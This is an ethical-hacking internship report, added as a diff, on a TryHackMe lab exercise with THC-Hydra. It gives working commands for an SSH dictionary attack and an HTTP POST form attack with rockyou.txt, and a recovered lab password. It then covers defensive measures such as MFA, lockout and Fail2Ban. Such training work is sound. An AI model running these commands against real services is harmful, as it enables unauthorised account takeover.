@@ -1,0 +1,361 @@
+# WEEK 5 — TASK 15
+# Report: Brute Force & Authentication Attacks (THC-Hydra)
+
+## Internship Details
+
+| Field | Details |
+|---|---|
+| Intern Name | Aobakwe Mokgothu Kugombo |
+| Username | @aobakwe |
+| Student ID | TBS-2026-1041 |
+| Track | Ethical Hacking Internship |
+| Batch | B-503 |
+| Week | Week 5 |
+| Task | Task 15 — Brute Force & Authentication Attacks (Hydra) |
+| Submission Date | November 18, 2026 |
+| Practical Environment | TryHackMe AttackBox and Hydra Challenge Lab |
+
+---
+
+## 1. Introduction: Brute Force and Authentication Attacks
+
+Brute force and dictionary attacks are automated authentication attacks in which an adversary systematically submits large numbers of username and password combinations in an attempt to gain unauthorized access to an application or network service.
+
+THC-Hydra is a parallelized network logon testing tool that supports authentication testing against multiple protocols and services, including:
+
+- SSH
+- FTP
+- HTTP and HTTPS web forms
+- SMB
+- RDP
+
+Weak, short or commonly reused passwords can make accounts vulnerable to automated password guessing, particularly when authentication systems lack rate limiting, account lockout controls and multi-factor authentication.
+
+This practical exercise used the `rockyou.txt` password wordlist to demonstrate password-based authentication testing against a simulated challenge target.
+
+**Primary learning objectives:**
+
+1. Locate and verify the `rockyou.txt` wordlist.
+2. Perform an SSH dictionary attack in the authorised lab.
+3. Verify discovered SSH credentials through an interactive connection.
+4. Examine an HTTP POST login form and document the Hydra testing methodology.
+5. Understand how organisations can defend against brute-force attacks.
+
+## 2. Practical Environment Configuration
+
+| Component | Configuration |
+|---|---|
+| Attacker machine | TryHackMe AttackBox |
+| Attacker IP | `10.114.153.231` |
+| Target machine | Hydra Challenge Lab |
+| Target IP | `10.114.157.190` |
+| SSH service | TCP port 22 |
+| Web service | TCP port 80 |
+| Target username | `molly` |
+| Wordlist | `/usr/share/wordlists/rockyou.txt` |
+| Wordlist size | 134 MB |
+| Wordlist entries reported by Hydra | 14,344,398 |
+
+All testing was performed in the supplied TryHackMe practice environment.
+
+## 3. Step 1 — Locating and Verifying the Password Wordlist
+
+### Objective
+
+Locate the standard `rockyou.txt` password wordlist in `/usr/share/wordlists/` and verify that it was extracted and available.
+
+### Command executed
+
+```bash
+ls -lh /usr/share/wordlists/rockyou.txt*
+```
+
+### Terminal output
+
+```text
+root@ip-10-114-153-231:~# ls -lh /usr/share/wordlists/rockyou.txt*
+-rw------- 1 root root 134M Sep 23  2015 /usr/share/wordlists/rockyou.txt
+```
+
+### Result
+
+The command confirmed that `rockyou.txt` was already extracted and accessible at:
+
+```text
+/usr/share/wordlists/rockyou.txt
+```
+
+The file size was approximately 134 MB.
+
+**Objective achieved:** The password wordlist was located and verified.
+
+## 4. Step 2 — SSH Dictionary Attack and Credential Verification
+
+### Objective
+
+Perform an authorised dictionary attack against the SSH service on the target machine, using the username `molly` and the `rockyou.txt` wordlist.
+
+### Command executed
+
+```bash
+hydra -l molly -P /usr/share/wordlists/rockyou.txt 10.114.157.190 -t 4 ssh -f
+```
+
+### Command breakdown
+
+| Option | Explanation |
+|---|---|
+| `hydra` | Starts the THC-Hydra authentication testing tool |
+| `-l molly` | Specifies the target username |
+| `-P /usr/share/wordlists/rockyou.txt` | Supplies the password wordlist |
+| `10.114.157.190` | Specifies the target IP address |
+| `-t 4` | Uses four parallel tasks |
+| `ssh` | Selects the SSH authentication service |
+| `-f` | Stops after a valid credential pair is found |
+
+### Terminal output
+
+```text
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 14344398 login tries (l:1/p:14344398)
+[DATA] attacking ssh://10.114.157.190:22/
+[22][ssh] host: 10.114.157.190   login: molly   password: butterfly
+[STATUS] attack finished for 10.114.157.190 (valid pair found)
+1 of 1 target successfully completed, 1 valid password found
+```
+
+### Result
+
+Hydra successfully identified a valid SSH credential pair:
+
+| Field | Result |
+|---|---|
+| Target | `10.114.157.190` |
+| Service | SSH |
+| Port | 22 |
+| Username | `molly` |
+| Discovered password | `butterfly` |
+| Valid credentials found | 1 |
+
+### Post-exploitation verification: SSH access
+
+After identifying the credentials, an SSH connection was established to verify whether the discovered username and password provided interactive access.
+
+**Command:**
+
+```bash
+ssh molly@10.114.157.190
+```
+
+**Observed shell prompt:**
+
+```text
+molly@ip-10-114-157-190:~$
+```
+
+### Verification result
+
+The interactive shell prompt confirmed that authentication succeeded and access to the target account was obtained.
+
+**Objective achieved:** The SSH dictionary attack identified a valid password, and the credentials were verified through an SSH login.
+
+## 5. Step 3 — HTTP POST Web Form Authentication Testing
+
+### Objective
+
+Examine the target web application login route and document the Hydra HTTP POST form testing methodology.
+
+### Endpoint discovery
+
+**Command executed:**
+
+```bash
+curl -s http://10.114.157.190
+```
+
+### Observed behaviour
+
+The application returned a redirect:
+
+```text
+Found. Redirecting to /login
+```
+
+This indicated that the login interface was located at:
+
+```text
+http://10.114.157.190/login
+```
+
+### Hydra HTTP POST form command documented
+
+```bash
+hydra -l molly -P /usr/share/wordlists/rockyou.txt 10.114.157.190 http-post-form "/login:username=^USER^&password=^PASS^:F=incorrect" -f
+```
+
+### Command breakdown
+
+| Component | Explanation |
+|---|---|
+| `hydra` | Authentication testing tool |
+| `-l molly` | Specifies the username |
+| `-P /usr/share/wordlists/rockyou.txt` | Supplies the password list |
+| `10.114.157.190` | Target web application host |
+| `http-post-form` | Selects HTTP POST form authentication testing |
+| `/login` | Login endpoint |
+| `username=^USER^` | Username parameter placeholder |
+| `password=^PASS^` | Password parameter placeholder |
+| `F=incorrect` | Failure-response indicator |
+| `-f` | Stops after a valid credential pair is found |
+
+### Result and evidence limitation
+
+The supplied report documents the HTTP POST command structure and the endpoint redirect to `/login`.
+
+It does not include a Hydra terminal result for this HTTP POST attempt. Therefore, this report records the web-form testing methodology as documented, but does not claim that Hydra discovered a valid web password or that HTTP authentication was successfully compromised.
+
+## 6. Step 4 — Summary of Practical Results
+
+| Target service | Host and port | Username | Wordlist | Result |
+|---|---|---|---|---|
+| SSH | `10.114.157.190:22` | `molly` | `rockyou.txt` | Password `butterfly` discovered; SSH shell access verified |
+| HTTP web application | `10.114.157.190:80` (`/login`) | `molly` | `rockyou.txt` | Redirect to `/login` observed; HTTP POST form testing command documented |
+
+### Main practical finding
+
+The SSH exercise demonstrated that a weak password present in a commonly used wordlist can be discovered through automated dictionary testing when appropriate authentication protections are absent.
+
+The successful SSH login verified that the recovered credential was valid in the challenge environment.
+
+## 7. Part 3 — Defensive Measures: Password Policy and Authentication Hardening
+
+Weak passwords remain a common authentication risk. Organisations should apply multiple defensive controls rather than relying on password complexity alone.
+
+### 7.1 Enforce strong password length and complexity
+
+Require strong passwords or passphrases, preferably at least 12–16 characters where appropriate.
+
+Long, unique passwords make dictionary-based guessing more difficult.
+
+Organisations should also prevent the use of common and previously compromised passwords.
+
+### 7.2 Implement multi-factor authentication
+
+MFA should be enforced across remote access and privileged entry points, including:
+
+- SSH access where supported through the authentication architecture.
+- VPN services.
+- Web portals.
+- Administrative dashboards.
+
+MFA adds an additional authentication factor, reducing the risk of account compromise when a password has been exposed.
+
+### 7.3 Configure account lockout and progressive rate limiting
+
+Authentication systems should detect repeated failed login attempts.
+
+Recommended controls include:
+
+- Temporary account lockout after repeated failures.
+- Progressive delays between authentication attempts.
+- Rate limiting based on account and source IP.
+- CAPTCHA or additional verification where appropriate.
+- Monitoring for unusual authentication patterns.
+
+The supplied report recommends temporary lockout after approximately three to five consecutive failed attempts, with a temporary period such as 15 minutes. Actual thresholds should be selected carefully to avoid account-lockout abuse and denial-of-service effects.
+
+### 7.4 Deploy automated intrusion prevention with Fail2Ban
+
+Fail2Ban can monitor authentication logs and apply temporary firewall bans when repeated suspicious login attempts are detected.
+
+For Linux SSH services, relevant log information may be found in:
+
+```text
+/var/log/auth.log
+```
+
+A properly configured Fail2Ban deployment can help reduce repeated automated login attempts.
+
+### 7.5 Disable SSH password authentication where practical
+
+For environments that support key-based authentication, SSH public-key authentication can replace password-based remote login.
+
+Relevant SSH configuration directives include:
+
+```text
+PasswordAuthentication no
+PermitRootLogin no
+```
+
+These settings belong in:
+
+```text
+/etc/ssh/sshd_config
+```
+
+They should only be applied after confirming that working key-based access and recovery access are available. The SSH configuration must be validated before restarting or reloading the service.
+
+### 7.6 Screen against breached password lists
+
+Organisations should check new and reset passwords against known compromised-password datasets.
+
+Examples include:
+
+- Common password lists such as `rockyou.txt`.
+- Known historical breach corpora.
+- Have I Been Pwned's Pwned Passwords service.
+
+Passwords identified as commonly compromised should be rejected.
+
+The recovered password `butterfly` illustrates the risk of using a password that appears in a widely known dictionary.
+
+## 8. Key Learning Outcomes
+
+The practical exercise demonstrated the following:
+
+1. **Wordlist preparation:** Verified the availability and size of `rockyou.txt`.
+2. **SSH authentication testing:** Used Hydra to test password candidates against an authorised SSH service.
+3. **Credential discovery:** Identified the valid `molly` account password as `butterfly`.
+4. **Access verification:** Established an interactive SSH session using the recovered credentials.
+5. **HTTP form methodology:** Identified the `/login` route and documented the HTTP POST form testing command.
+6. **Authentication defence:** Reviewed password policies, MFA, rate limiting, Fail2Ban, SSH key authentication and breached-password screening.
+
+## 9. TryHackMe Practical Lab Completion Evidence
+
+The supplied report identifies these mandatory practical rooms:
+
+- [TryHackMe — Hydra](https://tryhackme.com/room/hydra)
+- [TryHackMe — Brute It](https://tryhackme.com/room/bruteit)
+
+**Evidence limitation:** The supplied material names these mandatory rooms but does not include their completion screenshots, room completion messages, badges or individual scores. Those should be attached separately if required by the internship submission.
+
+## 10. Final Conclusion
+
+Week 5 Task 15 demonstrated how automated dictionary attacks can exploit weak password choices and insufficient authentication controls.
+
+The practical SSH test successfully identified the password for the `molly` account and verified access through an interactive SSH session. The HTTP section documented the login redirect and the Hydra POST form testing methodology, although no successful web-form credential discovery output was supplied.
+
+The exercise reinforced the importance of strong unique passwords, MFA, authentication rate limiting, intrusion prevention, secure SSH configuration and breached-password screening.
+
+**Overall practical result:** SSH credential discovery and access verification successful; HTTP POST testing methodology documented.
+
+---
+
+## 11. Evidence Checklist for Submission
+
+- [x] Intern name and student ID included.
+- [x] Practical environment and target details documented.
+- [x] `rockyou.txt` location and file size verified.
+- [x] Hydra SSH command documented.
+- [x] SSH credential discovery output recorded.
+- [x] SSH interactive access verified.
+- [x] HTTP redirect to `/login` recorded.
+- [x] HTTP POST form testing methodology documented.
+- [x] Defensive recommendations included.
+- [ ] TryHackMe Hydra room completion proof attached.
+- [ ] TryHackMe Brute It room completion proof attached.
+
+**Report prepared for:** Ethical Hacking Internship — Batch B-503  
+**Task:** Week 5, Task 15 — Brute Force & Authentication Attacks (Hydra)  
+**Intern:** Aobakwe Mokgothu Kugombo  
+**Student ID:** TBS-2026-1041  
+**Submission date:** November 18, 2026
